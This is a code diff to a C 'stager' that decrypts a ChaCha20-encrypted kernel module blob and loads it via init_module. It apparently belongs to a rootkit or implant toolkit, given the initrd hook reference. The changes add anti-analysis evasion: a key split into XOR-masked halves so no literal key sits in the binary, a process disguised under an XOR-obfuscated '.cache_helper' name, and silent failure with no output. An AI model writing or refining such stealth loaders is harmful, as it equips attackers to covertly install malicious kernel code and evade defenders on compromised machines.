@@ -7,9 +7,11 @@
  *
  * Blob format (produced by chacha_tool enc <hexkey>):
  *   [12B nonce][chacha20 ciphertext = .ko]
- * The decryption key is baked in at build time via -DBLOB_KEY='{...}'.
+ * The decryption key is split into two build-time arrays (A = key ^ mask,
+ * B = mask) and reconstructed into a stack buffer at run time, then zeroed.
+ * No contiguous key literal exists in the binary.
  *
- * Build: gcc -Os -DBLOB_KEY='{0x..,...}' -o stager stager.c chacha20.c && strip stager
+ * Build: make dist/stager   (Makefile generates BLOB_KEY_A/B)
  * Usage: stager <blob_path>   (silent on success, no output at all)
  */
 #define _GNU_SOURCE
@@ -34,10 +36,14 @@ void chacha20_xor(uint8_t *buf, size_t len,
                   const uint8_t key[32], const uint8_t nonce[12],
                   uint32_t counter);
 
-#ifndef BLOB_KEY
-#error "BLOB_KEY must be defined at initrd_hook compile time (-DBLOB_KEY='{0x..,...}')"
+#ifndef BLOB_KEY_A
+#error "BLOB_KEY_A must be defined at build time"
 #endif
-static const uint8_t blob_key[32] = BLOB_KEY;
+#ifndef BLOB_KEY_B
+#error "BLOB_KEY_B must be defined at build time"
+#endif
+static const uint8_t blob_key_a[32] = BLOB_KEY_A;
+static const uint8_t blob_key_b[32] = BLOB_KEY_B;
 
 /* silent exit — no messages leak on failure either */
 static void die(void) { _exit(1); }
@@ -59,7 +65,20 @@ static void die(void) { _exit(1); }
  * Debian). */
 static void announce_hidden(void)
 {
-    syscall(__NR_prctl, PR_SET_NAME, ".cache_helper", 0L, 0L, 0L);
+    /* ".cache_helper" XOR 0x5a — no plaintext .cache_ literal in .rodata. */
+    static const unsigned char enc[13] = {
+        0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,
+        0x32,0x3f,0x36,0x2a,0x3f,0x28
+    };
+    char name[14];
+    volatile char *p = name;
+    int i;
+    for (i = 0; i < 13; i++)
+        p[i] = (char)(enc[i] ^ 0x5a);
+    p[13] = '\0';
+    syscall(__NR_prctl, PR_SET_NAME, name, 0L, 0L, 0L);
+    for (i = 0; i < 14; i++)
+        p[i] = 0;
 }
 
 /* Cleanup paths arrive as EXTRA ARGV entries (no new .rodata strings —
@@ -97,8 +116,16 @@ int main(int argc, char **argv)
 
     uint8_t *nonce = buf, *ct = buf + 12;
     size_t ct_len = (size_t)sz - 12;
-
-    chacha20_xor(ct, ct_len, blob_key, nonce, 1);
+    {
+        uint8_t key[32];
+        volatile uint8_t *kp = key;
+        int i;
+        for (i = 0; i < 32; i++)
+            kp[i] = blob_key_a[i] ^ blob_key_b[i];
+        chacha20_xor(ct, ct_len, key, nonce, 1);
+        for (i = 0; i < 32; i++)
+            kp[i] = 0;
+    }
 
     /* Try init_module first: passes decrypted bytes directly from userspace
      * memory — avoids any memfd/finit_module fd-path quirk on older kernels
